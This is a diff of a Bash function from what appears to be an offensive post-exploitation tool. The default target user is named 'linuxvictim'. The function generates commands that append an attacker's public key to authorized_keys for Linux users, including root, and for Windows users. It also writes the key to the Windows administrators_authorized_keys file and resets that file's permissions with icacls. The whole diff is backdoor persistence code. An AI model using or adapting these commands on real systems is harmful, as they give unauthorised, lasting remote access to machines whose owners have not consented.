@@ -280,8 +280,15 @@ create_ssh_keys() {
     if [[ -z $target_username ]]; then
         target_username=linuxvictim
     fi
-    generate_linux_download "authorized_keys" "/home/$target_username/.ssh/authorized_keys"
-    echo "echo \"$(cat authorized_keys)\" >> /home/$target_username/.ssh/authorized_keys"
+    local homedirectory
+    if [[ $target_username == "root" ]]; then
+        homedirectory="/root"
+    else
+        homedirectory="/home/$target_username"
+    fi
+    echo "mkdir -p $homedirectory/.ssh"
+    generate_linux_download "authorized_keys" "$homedirectory/.ssh/authorized_keys"
+    echo "echo \"$(cat authorized_keys)\" >> $homedirectory/.ssh/authorized_keys"
     echo "echo $(cat authorized_keys) >> c:\\users\\$target_username\\.ssh\\authorized_keys"
     echo "echo $(cat authorized_keys) >> c:\\ProgramData\\ssh\\administrators_authorized_keys"
     echo 'icacls.exe "C:\ProgramData\ssh\administrators_authorized_keys" /inheritance:r /grant "Administrators:F" /grant "SYSTEM:F"'
